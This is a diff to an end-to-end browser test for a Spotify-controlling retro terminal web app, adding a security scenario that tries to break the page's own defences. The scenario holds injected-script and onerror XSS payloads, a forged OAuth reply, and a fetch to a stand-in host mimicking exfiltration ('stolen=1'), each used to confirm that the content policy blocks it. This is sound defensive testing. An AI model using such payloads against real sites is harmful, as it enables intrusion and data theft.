@@ -1,42 +1,36 @@
 // End-to-end check: the real app in headless Chrome, driven only by key presses, talking to the
 // stand-in Spotify in mock-spotify.mjs. Run with `npm run e2e`. Screenshots land in tools/shots/.
-import http from 'node:http';
 import fs from 'node:fs';
 import path from 'node:path';
 import { launch, sleep, root, here } from './chrome.mjs';
+import { serveProject } from './serve.mjs';
 import { createMock } from './mock-spotify.mjs';
 import { buildDemoPage } from './build-demo-page.mjs';
 
 const shots = path.join(here, 'shots');
-const TYPES = {
-  '.html': 'text/html; charset=utf-8', '.js': 'text/javascript; charset=utf-8', '.mjs': 'text/javascript; charset=utf-8',
-  '.css': 'text/css; charset=utf-8', '.png': 'image/png', '.webmanifest': 'application/manifest+json', '.json': 'application/json',
-};
+const REAL_HOSTS = "connect-src 'self' https://api.spotify.com https://accounts.spotify.com";
+const SCOPES = 'user-read-playback-state user-read-currently-playing user-modify-playback-state';
+let config = {};
+let mockPort = 0;
 
-/* Serves the project as it is, with two test-only changes: config.js comes from the scenario,
-   and app.js gets one line added that lets the test read the terminal's state. */
-function serveApp(getConfig) {
-  const server = http.createServer((req, res) => {
-    const u = new URL(req.url, 'http://app');
-    let p = decodeURIComponent(u.pathname);
-    if (p === '/') p = '/index.html';
-    const headers = { 'Cache-Control': 'no-store' };
-    if (p === '/config.js') {
-      res.writeHead(200, { ...headers, 'Content-Type': TYPES['.js'] });
-      return res.end('window.MUSIC6000 = ' + JSON.stringify(getConfig()) + ';');
+/* Serves the project as it is, with three test-only changes: config.js comes from the scenario,
+   app.js gets one line added that lets the test read the terminal's state, and the one line of the
+   page's content policy that names Spotify's servers names the stand-in instead. The rest of the
+   policy is the real one, so everything here runs under it. */
+const app = serveProject({
+  extra: {
+    '/config.js': () => ({ type: 'text/javascript; charset=utf-8', body: 'window.MUSIC6000 = ' + JSON.stringify(config) + ';' }),
+    '/framed.html': () => ({ type: 'text/html; charset=utf-8', body: '<!doctype html><meta charset="utf-8"><link rel="icon" href="data:,"><title>a page framing the terminal</title><iframe src="/" width="900" height="600"></iframe>' }),
+  },
+  rewrite: (urlPath, text) => {
+    if (urlPath === '/js/app.js') return text + '\nwindow.__dbg = { T, S, P, Sound, Music };\n';
+    if (urlPath === '/index.html') {
+      if (!text.includes(REAL_HOSTS)) throw new Error('index.html no longer limits connections to Spotify');
+      return text.replace(REAL_HOSTS, "connect-src 'self' http://127.0.0.1:" + mockPort);
     }
-    const file = path.join(root, p);
-    if (!file.startsWith(root + path.sep) || !fs.existsSync(file) || fs.statSync(file).isDirectory()) { res.writeHead(404, headers); return res.end('not found'); }
-    let body = fs.readFileSync(file);
-    if (p === '/js/app.js') body = Buffer.concat([body, Buffer.from('\nwindow.__dbg = { T, S, P, Sound, Music };\n')]);
-    res.writeHead(200, { ...headers, 'Content-Type': TYPES[path.extname(file)] || 'application/octet-stream' });
-    return res.end(body);
-  });
-  return {
-    listen: () => new Promise((ok) => server.listen(0, '127.0.0.1', () => ok(server.address().port))),
-    close: () => new Promise((ok) => server.close(ok)),
-  };
-}
+    return undefined;
+  },
+});
 
 const results = [];
 function check(ok, label, detail = '') {
@@ -44,17 +38,16 @@ function check(ok, label, detail = '') {
   console.log((ok ? '  ok   ' : '  FAIL ') + label + (ok || !detail ? '' : '\n         ' + String(detail).split('\n').join('\n         ')));
 }
 
-let config = {};
-const app = serveApp(() => config);
 const appPort = await app.listen();
 const appUrl = `http://127.0.0.1:${appPort}/`;
 const mock = createMock({ clientId: 'test-client-id', redirectUris: [appUrl] });
-const mockPort = await mock.listen();
+mockPort = await mock.listen();
 const page = await launch();
 
 const transcript = () => page.js('__dbg.T.lines.map((l) => l.map((c) => c.c).join("").trimEnd()).join("\\n")');
 const statusBar = () => page.js('__dbg.T.status.left + " | " + __dbg.T.status.right');
-const lamp = (id) => page.js(`document.getElementById("lamp-${id}").dataset.state`);
+/* The states the old lamps showed: pwr, link, play, snd. They live on the tube element now. */
+const lamp = (id) => page.js(`document.getElementById("tube").dataset["${id}"]`);
 async function waitFor(fn, what, timeout = 25000) {
   const t0 = Date.now();
   while (Date.now() - t0 < timeout) {
@@ -93,7 +86,7 @@ const scenarios = {
     await waitFor(() => page.js('location.search === "" && document.readyState === "complete" && !!window.__dbg && __dbg.S.mode === "standby" && __dbg.Music.linked()'), 'the return from the login');
     const auth = mock.sent('GET', '/authorize')[0];
     check(auth && auth.query.client_id === 'test-client-id' && auth.query.code_challenge_method === 'S256' && auth.query.redirect_uri === appUrl, 'login request carries the client id, PKCE and the exact redirect address');
-    check(auth && /user-modify-playback-state/.test(auth.query.scope) && /user-read-playback-state/.test(auth.query.scope), 'login asks for playback scopes');
+    check(auth && auth.query.scope === SCOPES, 'login asks for playback control and nothing about the account', auth && auth.query.scope);
     const swap = mock.sent('POST', '/api/token')[0];
     check(swap && swap.body.grant_type === 'authorization_code' && swap.body.code_verifier === '(sent)' && !('client_secret' in swap.body), 'code is swapped for tokens with a verifier and no secret');
     check(await page.js('location.href') === appUrl, 'the code is cleaned out of the address bar');
@@ -183,6 +176,100 @@ const scenarios = {
     check(await lamp('link') === 'warn', 'LINK lamp is amber again');
     await line('status');
     await says('ARCHIVE NOT LINKED.');
+    const strangers = [...new Set(page.requests)].filter((u) => !u.startsWith(appUrl) && !u.startsWith(`http://127.0.0.1:${mockPort}/`));
+    check(strangers.length === 0, 'through all of that the page contacted nobody but itself and Spotify', strangers.join('\n'));
+  },
+
+  /* The page's own defences, tried from the inside. */
+  async security() {
+    config = { clientId: 'test-client-id', authBase: `http://127.0.0.1:${mockPort}`, apiBase: `http://127.0.0.1:${mockPort}/v1`, sleepAfterMinutes: 0 };
+    await page.view(1180, 820, 2, 'light');
+    await page.goto(appUrl);
+    await wakeUp();
+    const policy = await page.js('document.querySelector("meta[http-equiv=Content-Security-Policy]").content');
+    check(/default-src 'none'/.test(policy) && /script-src 'self'(;|$)/.test(policy) && !/unsafe-inline|unsafe-eval|\*|https?:\/\/(?!127\.0\.0\.1)/.test(policy), 'the page carries a strict content policy', policy);
+
+    const before = page.errors.length;
+    const script = await page.js(`(() => { try { const s = document.createElement('script'); s.textContent = 'window.__injected = 1'; document.head.appendChild(s); } catch (e) { return 'refused'; } return window.__injected ? 'ran' : 'blocked'; })()`);
+    check(script !== 'ran', 'a script injected into the page does not run', script);
+    const handler = await page.js(`(() => { try { const d = document.createElement('div'); d.setAttribute('onclick', 'window.__clicked = 1'); document.body.appendChild(d); d.click(); d.remove(); } catch (e) { return 'refused'; } return window.__clicked ? 'ran' : 'blocked'; })()`);
+    check(handler !== 'ran', 'an injected click handler does not run', handler);
+    const markup = await page.js(`(() => { try { const d = document.createElement('div'); d.innerHTML = '<img src="x" onerror="window.__img = 1">'; return 'accepted'; } catch (e) { return 'refused'; } })()`);
+    check(markup === 'refused', 'writing raw HTML into the page is refused outright', markup);
+    /* The debugger is normally let off this rule, so ask for it to be held to it like page code is. */
+    const evaluated = (await page.send('Runtime.evaluate', {
+      expression: `(() => { try { return new Function('return 1')() === 1 ? 'ran' : 'odd'; } catch (e) { return 'refused'; } })()`,
+      returnByValue: true, allowUnsafeEvalBlockedByCSP: false,
+    })).result.value;
+    check(evaluated === 'refused', 'building code from text is refused', evaluated);
+    /* Asking for an outside address must be stopped by the page's own policy before anything is sent.
+       The browser reports such a stop as an event naming the rule; a mere network failure would not. */
+    const reach = await page.js(`new Promise((done) => {
+      const seen = (ev) => { document.removeEventListener('securitypolicyviolation', seen); done(ev.effectiveDirective + ' ' + ev.blockedURI); };
+      document.addEventListener('securitypolicyviolation', seen);
+      fetch('https://example.com/collect?stolen=1', { mode: 'no-cors' }).then(() => done('sent'), () => setTimeout(() => done('failed without a policy report'), 300));
+    })`, true);
+    check(/^connect-src https:\/\/example\.com/.test(reach), 'the page cannot send anything to an address it was not told about', reach);
+    check(!page.requests.some((u) => u.includes('example.com')), 'and no such request left the browser');
+    await sleep(200);
+    const noise = page.errors.splice(before);          // the browser logs each refusal above; that is the point
+    check(noise.length > 0, 'and the browser reported those refusals', String(noise.length));
+
+    /* Words in the address bar must not reach the screen. */
+    await page.goto(appUrl + '?error=' + encodeURIComponent('PHONE 0800 123 456 NOW') + '&state=x');
+    await wakeUp();
+    await says('SPOTIFY LINK WAS REFUSED.');
+    let t = await transcript();
+    check(!/PHONE|0800/.test(t), 'text planted in the address is not echoed on the tube', t);
+    check(await page.js('location.search') === '', 'and is cleaned out of the address');
+
+    /* A login reply the terminal never asked for must not link it. */
+    const swaps = mock.sent('POST', '/api/token').length;
+    await page.goto(appUrl + '?code=FORGED-CODE&state=FORGED-STATE');
+    await wakeUp();
+    await says('SPOTIFY LINK FAILED.');
+    check(await page.js('__dbg.Music.linked()') === false && mock.sent('POST', '/api/token').length === swaps, 'a forged login reply is thrown away without being sent anywhere');
+
+    /* Inside another page's frame it will not act for the account at all. */
+    await page.goto(appUrl + 'framed.html', 1500);
+    await waitFor(() => page.js('!!document.querySelector("iframe").contentWindow.__dbg'), 'the framed copy');
+    check(await page.js('document.querySelector("iframe").contentWindow.__dbg.Music.kind') === 'demo', 'framed inside another page, it runs as a demo unit only');
+  },
+
+  /* The recorded sounds: fetched from the page's own folder, made ready at the first key, and used. */
+  async recordings() {
+    config = { soundPack: 'sounds/pack.json', sleepAfterMinutes: 0 };
+    await page.view(1180, 820, 2, 'dark');
+    page.requests.length = 0;
+    await page.goto(appUrl);
+    await dormant();
+    check(await page.js('__dbg.Sound.pack.sounds.length') === 0, 'before any key is pressed, no sound has been made ready');
+    await page.key('x');
+    await ready();
+    await page.js('__dbg.Sound.settle()', true);
+    const got = await page.js('__dbg.Sound.pack');
+    const want = ['ambience', 'deny', 'error', 'error2', 'fault', 'feed', 'hum', 'key', 'ok', 'ok2', 'powerOff', 'powerOn', 'print', 'print2', 'seek'];
+    check(got.name === 'Period hardware' && JSON.stringify(got.sounds) === JSON.stringify(want), 'every recording in the pack was fetched and made ready', JSON.stringify(got));
+    const fetched = [...new Set(page.requests)].filter((u) => /\/sounds\//.test(u));
+    check(fetched.length === 25 && fetched.every((u) => u.startsWith(appUrl + 'sounds/')), 'the list and its 24 clips came from the page\u2019s own folder', fetched.length + ' requests');
+    await line('play starman');
+    await says('PLAYBACK STARTED.', 'commands run as before with recorded sounds');
+    check(await page.js('__dbg.Sound.voice') === 1, 'sound set 1 to begin with');
+    await line('voice');
+    await says('SOUND SET 2 SELECTED.');
+    check(await page.js('__dbg.Sound.voice') === 2, 'VOICE swaps to sound set 2');
+    await line('plya');
+    await line('voice 1');
+    check(await page.js('__dbg.Sound.voice') === 1, 'VOICE 1 swaps back');
+    await page.goto(appUrl);
+    await wakeUp();
+    await line('voice 2');
+    await page.goto(appUrl);
+    await wakeUp();
+    check(await page.js('__dbg.Sound.voice') === 2, 'the chosen sound set is remembered');
+    await line('voice 1');
+    await line('test');
+    await says('TEST COMPLETE.', 'TEST plays every sound without a hitch');
   },
 
   /* The demo unit, dark housing: no Spotify at all. */
@@ -192,6 +279,7 @@ const scenarios = {
     await page.goto(appUrl);
     await wakeUp();
     await says('ARCHIVE ....... DEMO UNIT');
+    check((await statusBar()).includes('MU/SIC 6000  DEMO'), 'the status bar says it is a demo unit', await statusBar());
     const grid = await page.js('[__dbg.T.cols, __dbg.T.rows]');
     check(grid[0] >= 38 && grid[0] <= 42 && grid[1] >= 13, 'full-screen tube gives about 40 columns and plenty of rows', grid.join(' x '));
     await line('help');
@@ -213,9 +301,9 @@ const scenarios = {
     await line('status');
     await says('NEXT IN LINE: ROCKET MAN');
     await line('sound off');
-    check(await lamp('snd') === 'off', 'SOUND OFF puts the SND lamp out');
+    check(await lamp('snd') === 'off' && (await statusBar()).includes('MUTE'), 'SOUND OFF shows MUTE in the status bar', await statusBar());
     await line('sound on');
-    check(await lamp('snd') === 'go', 'SOUND ON lights it again');
+    check(await lamp('snd') === 'go' && !(await statusBar()).includes('MUTE'), 'SOUND ON clears it', await statusBar());
     await line('help 2');
     await says('MORE COMMANDS');
     await line('link');
@@ -248,10 +336,17 @@ const scenarios = {
     const skeleton = '<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover"><style>:root{color-scheme:light;padding:env(safe-area-inset-top,0px) 0 env(safe-area-inset-bottom,0px)}body{margin:0;font:14px system-ui,sans-serif}img{max-width:100%}[hidden]{display:none!important}</style></head><body>';
     fs.mkdirSync(path.join(root, 'dist'), { recursive: true });
     fs.writeFileSync(path.join(root, 'dist', 'preview.html'), skeleton + buildDemoPage({ debug: true }) + '</body></html>');
+    /* The packed page expects the sounds folder beside it, as it will be when published. */
+    fs.mkdirSync(path.join(root, 'dist', 'sounds'), { recursive: true });
+    for (const f of fs.readdirSync(path.join(root, 'sounds'))) {
+      if (/\.(wav|json)$/.test(f)) fs.copyFileSync(path.join(root, 'sounds', f), path.join(root, 'dist', 'sounds', f));
+    }
     await page.view(1024, 700, 2, 'light');
     await page.goto(appUrl + 'dist/preview.html');
     await wakeUp();
     await says('ARCHIVE ....... DEMO UNIT', 'the packed page boots as a demo unit');
+    await page.js('__dbg.Sound.settle()', true);
+    check(await page.js('__dbg.Sound.pack.sounds.length') === 15, 'and plays the recordings published beside it');
     await line('play starman');
     await says('PLAYBACK STARTED.');
     check(!(await page.js('document.getElementById("keys").hidden')), 'the packed page offers a KEYS button');
